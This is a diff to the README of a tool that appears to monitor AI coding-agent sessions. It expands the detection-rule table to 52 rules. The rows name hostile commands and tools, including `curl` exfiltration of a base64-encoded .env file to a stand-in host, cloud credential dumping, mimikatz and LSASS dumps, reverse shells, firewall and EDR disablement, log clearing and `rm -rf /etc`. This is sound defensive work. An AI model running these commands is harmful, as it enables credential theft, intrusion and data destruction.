@@ -181,6 +181,35 @@ The HTML replay shows only selected executable names, tool categories, line numb
 | `EXTERNAL_DATA_TRANSFER` | network-exfiltration | high (critical with credentials, one level lower in the local network) | `curl -d/-F/-T`, `wget --post-*`, `nc` with piped input, `scp`, `rsync` to remote, and code with an HTTP client. A file with credentials or encoded data in the address of a request, as in `curl "https://x.example/?d=$(base64 < .env)"` or `dig`. A file with credentials that goes to `ssh`, `gh gist create`, `aws s3 cp` and similar tools. Requests to `localhost` are not reported. |
 | `OUTBOUND_NETWORK` | network-exfiltration | low | Plain downloads (`curl`/`wget` without upload flags, code with an HTTP client), `ssh`, `WebFetch` (URL query redacted), except from `localhost`. |
 | `POSSIBLE_EXFIL_CHAIN` | network-exfiltration | critical (correlation, medium confidence) | A secret or sensitive file access earlier in the same session followed by an outbound data transfer. |
+| `PROMPT_INJECTION_IN_TOOL_OUTPUT` | prompt-injection | high | Instruction-override, role-override, or system-prompt-extraction directives in tool results, or hidden bidirectional/tag/repeated zero-width Unicode that can conceal instructions. |
+| `CLOUD_METADATA_ACCESS` | credential-exfiltration | high | Requests to cloud instance metadata endpoints (AWS/Azure/GCP `169.254.169.254`, AWS IMDSv6 `fd00:ec2::254`, `metadata.google.internal` / `metadata.azure.internal`), including IMDSv2 token requests and PowerShell metadata/header patterns. |
+| `KUBERNETES_SECRET_ACCESS` | credential-exfiltration | high | `kubectl get/describe secret(s)` (including YAML/JSON/wide output) or reads of `/var/run/secrets/kubernetes.io/serviceaccount/` (token, namespace, ca.crt). |
+| `CLOUD_CREDENTIAL_HARVEST` | credential-exfiltration | high | Cloud CLI commands that print or dump credentials/tokens, such as `aws configure get ...`, `aws sts get-session-token`, `aws ssm get-parameter --with-decryption`, `aws secretsmanager get-secret-value`, `gcloud auth print-access-token`/`print-identity-token`, `gcloud secrets versions access`, `az account get-access-token`, `az keyvault secret show`, `doctl auth token`, or `gh auth token`. |
+| `PASSWORD_DUMP_ATTEMPT` | credential-exfiltration | high | Reads/copies of password hash stores (`/etc/shadow`, `/etc/gshadow`, `/etc/master.passwd`), Windows credential hive exports (`reg save HKLM\SAM/SYSTEM/SECURITY`), or credential-dumping/cracking tools (`unshadow`, `john`, `hashcat`, `mimikatz`, `secretsdump.py`, `pwdump`, `lazagne`). |
+| `CREDENTIAL_STORE_DUMP` | credential-exfiltration | high | LSASS/credential-store dumps (`procdump ... lsass`, `rundll32 ... comsvcs.dll, MiniDump ... lsass`), macOS keychain extraction/export (`security dump-keychain`, `security find-*-password -w`, `security export -k`), or direct access/copy of browser credential/cookie databases (Chrome/Edge/Brave/Firefox profile `Login Data`, `Cookies`/`cookies.sqlite`). |
+| `GIT_REMOTE_TAMPERING` | destructive-command | high | Git commands that tamper with remotes: force push (`--force`/`-f` or `+refspec`), `git push --mirror`, remote branch/tag deletion (`--delete` or `:refspec`), or `git remote set-url`/`remove`/`rm`. |
+| `SUID_PERMISSION_CHANGE` | privilege-escalation | high | `chmod` setting setuid/setgid/sticky bits (e.g. `u+s`, `g+s`, `+s`, or numeric modes like `4755`/`2755`/`1755`). |
+| `ACCOUNT_PRIVILEGE_CHANGE` | privilege-escalation | high | User-account creation or admin-group privilege grants (e.g. `useradd`, `net user ... /add`, `usermod -aG sudo`, `net localgroup administrators ... /add`, `Add-LocalGroupMember`). |
+| `GIT_HOOK_BYPASS` | defense-evasion | medium | Git commands that disable or redirect hooks via command-line config, such as `git -c core.hooksPath=/dev/null ...` or `git config core.hooksPath <path>`. |
+| `CONTAINER_ESCAPE_ATTEMPT` | privilege-escalation | high | Container escape/runtime-socket abuse: `nsenter` entering host namespaces (e.g. targeting PID 1) or `curl`/`wget` talking to the Docker socket (`/var/run/docker.sock`, `/run/docker.sock`). |
+| `REVERSE_SHELL` | network-exfiltration | critical | Reverse/remote interactive shell or C2-style command patterns that connect back to an attacker or listen for such a connection. |
+| `REMOTE_TUNNEL` | remote-access | high | Network tunnels/port forwards used for remote access or exfiltration (e.g. `ssh -R/-L/-D`, `ngrok http/tcp`, `cloudflared tunnel`, `chisel`, `frpc`, `localtunnel`/`lt --port`). |
+| `ACTIVE_RECON_SCAN` | execution | medium | Active reconnaissance/port-scanner execution (`nmap`, `masscan`, `rustscan`, `zmap`, `netdiscover`). |
+| `SCREEN_CAPTURE_COMMAND` | credential-exfiltration | medium | Screen/window capture commands (`screencapture`, `scrot`, `gnome-screenshot`, ImageMagick `import -window`, `grim`/`slurp`). |
+| `OBFUSCATED_COMMAND_EXECUTION` | obfuscation | high | Encoded/obfuscated command execution: decode-and-run with a shell/interpreter, eval/source of decoded text, or decoded code passed to an interpreter exec/eval/system path. |
+| `CRYPTO_MINER_EXECUTION` | resource-hijack | high | Known cryptominer binaries, miner-pool stratum endpoints, or download-and-run miner patterns. |
+| `PERSISTENCE_MECHANISM` | persistence | high | Persistence setup via crontab, systemd/launchd, startup files, scheduled tasks, registry Run keys, or shell profile edits. |
+| `SECURITY_TOOL_DISABLEMENT` | defense-evasion | high | Disabling/tampering with host security controls: firewalls (ufw/firewalld/iptables/Windows Firewall), auditing/logging (auditd/auditctl), endpoint protection (Windows/Microsoft Defender), or named EDR/monitoring agents (Falcon Sensor, CrowdStrike, SentinelOne). |
+| `FIREWALL_DISABLEMENT` | defense-evasion | high | Firewall disable/flush commands (`ufw disable`, stop/disable `firewalld`/`ufw`, `iptables -F/-X/--flush`, `nft flush ruleset`, `netsh advfirewall ... state off`, `Set-NetFirewallProfile -Enabled False`, `pfctl -d`). |
+| `REMOTE_DESKTOP_ENABLEMENT` | defense-evasion | high | Windows Remote Desktop enablement or RDP firewall rule opening (e.g. `fDenyTSConnections` set to `0`, `netsh advfirewall ... remote desktop ... enable=Yes`, `Enable-NetFirewallRule -DisplayGroup "Remote Desktop"`). |
+| `MAC_POLICY_DISABLEMENT` | defense-evasion | high | MAC policy weakening/disablement: SELinux permissive/disabled (`setenforce 0/Permissive`, `semanage permissive -a`) or AppArmor profile/service disablement (`aa-disable`, `aa-teardown`, `apparmor_parser -R`, stop/disable AppArmor). |
+| `ANTI_FORENSICS` | defense-evasion | high | Trace-clearing commands: shell history erase/disable, truncation/removal of logs under `/var/log` or the system journal, or secure-delete/shred of evidence. |
+| `SHADOW_COPY_DELETION` | defense-evasion | high | Windows shadow copy/backup catalog deletion or boot-recovery disablement (`vssadmin`/`wmic shadowcopy delete`, `wbadmin delete ...`, `bcdedit` recovery/bootstatus tampering, `diskshadow delete`). |
+| `DYNAMIC_LINKER_INJECTION` | defense-evasion | high | Dynamic linker/shared-library injection (`LD_PRELOAD`, `DYLD_INSERT_LIBRARIES`) or writes to linker preload config (`/etc/ld.so.preload`, `/etc/ld.so.conf.d/`). |
+| `SHELL_ENV_HIJACK` | defense-evasion | medium | Shell/runtime startup-hook variable hijack set to a non-empty value (e.g. `BASH_ENV`, `ENV`, `PROMPT_COMMAND`, `PYTHONSTARTUP`, `PERL5OPT`, `NODE_OPTIONS`, `RUBYOPT`). |
+| `GATEKEEPER_BYPASS` | defense-evasion | high | macOS Gatekeeper disablement (`spctl --master-disable`/`--global-disable`) or quarantine removal (`xattr -d/-dr/-rd com.apple.quarantine`, or `xattr -c/-cr/-rc` on apps/packages/disk images). |
+| `WINDOWS_EVENT_LOG_CLEAR` | defense-evasion | high | Windows event log clearing/removal (`wevtutil cl`/`clear-log`, PowerShell `Clear-EventLog`, `Remove-EventLog`). |
+| `WINDOWS_LOLBIN_ABUSE` | defense-evasion | high | Built-in Windows LOLBin download/decode/execute abuse (`certutil -urlcache`/`-decode`, `bitsadmin /transfer`, `mshta http(s):...`, `regsvr32 /i:http... scrobj.dll`, `wmic process call create`, `rundll32 javascript:`). |
 
 Run `agent-soc rules` for full descriptions, remediations, and per-rule
 limitations.
@@ -191,15 +220,23 @@ Summary derived from current `agent-soc rules --json` output (built-ins only; cu
 
 | Category | Rules | Default severity mix | Example rule IDs |
 |---|---:|---|---|
-| `destructive-command` | 8 | 2 critical, 4 high, 2 medium | `DESTRUCTIVE_RM`, `REMOTE_CODE_EXECUTION` |
+| `defense-evasion` | 12 | 10 high, 2 medium | `GIT_HOOK_BYPASS`, `SECURITY_TOOL_DISABLEMENT` |
+| `destructive-command` | 9 | 2 critical, 5 high, 2 medium | `DESTRUCTIVE_RM`, `REMOTE_CODE_EXECUTION` |
+| `credential-exfiltration` | 6 | 5 high, 1 medium | `CLOUD_METADATA_ACCESS`, `KUBERNETES_SECRET_ACCESS` |
+| `network-exfiltration` | 4 | 2 critical, 1 high, 1 low | `EXTERNAL_DATA_TRANSFER`, `REVERSE_SHELL` |
+| `privilege-escalation` | 4 | 3 high, 1 medium | `SUDO_EXECUTION`, `SUID_PERMISSION_CHANGE` |
 | `secret-exposure` | 4 | 4 high | `SECRET_IN_TOOL_OUTPUT`, `SECRET_IN_FILE_WRITE` |
-| `network-exfiltration` | 3 | 1 critical, 1 high, 1 low | `EXTERNAL_DATA_TRANSFER`, `OUTBOUND_NETWORK` |
 | `self-escalation` | 3 | 1 high, 2 medium | `SELF_PERMISSION_CHANGE`, `INSTRUCTION_FILE_MODIFIED` |
 | `safety-bypass` | 2 | 1 high, 1 medium | `SAFETY_CHECK_DISABLED`, `CONTAINER_HOST_ACCESS` |
 | `scope-violation` | 2 | 1 high, 1 medium | `WRITE_OUTSIDE_WORKSPACE`, `SENSITIVE_PATH_WRITE` |
-| `privilege-escalation` | 1 | 1 medium | `SUDO_EXECUTION` |
+| `execution` | 1 | 1 medium | `ACTIVE_RECON_SCAN` |
+| `obfuscation` | 1 | 1 high | `OBFUSCATED_COMMAND_EXECUTION` |
+| `persistence` | 1 | 1 high | `PERSISTENCE_MECHANISM` |
+| `prompt-injection` | 1 | 1 high | `PROMPT_INJECTION_IN_TOOL_OUTPUT` |
+| `remote-access` | 1 | 1 high | `REMOTE_TUNNEL` |
+| `resource-hijack` | 1 | 1 high | `CRYPTO_MINER_EXECUTION` |
 
-Total: 23 built-in rules across 7 categories.
+Total: 52 built-in rules across 15 categories.
 
 Explore the current rule set:
 
@@ -929,12 +966,6 @@ Open work, with the most useful items first. The examples show what `main` did o
 - **Nested commands:** `curl -k` in `ssh host "..."` is missed. So are
   `"$(case $x in a) rm -rf /etc;; esac)"` and a script that Python code writes and the
   shell then runs.
-
-**Before the next release**
-
-- [What it detects](#what-it-detects) lists 23 of the 52 rules, and the changelog has no
-  entries for the pull requests after
-  [#205](https://github.com/cynkai/agent-soc/pull/205).
 
 ## Development
 
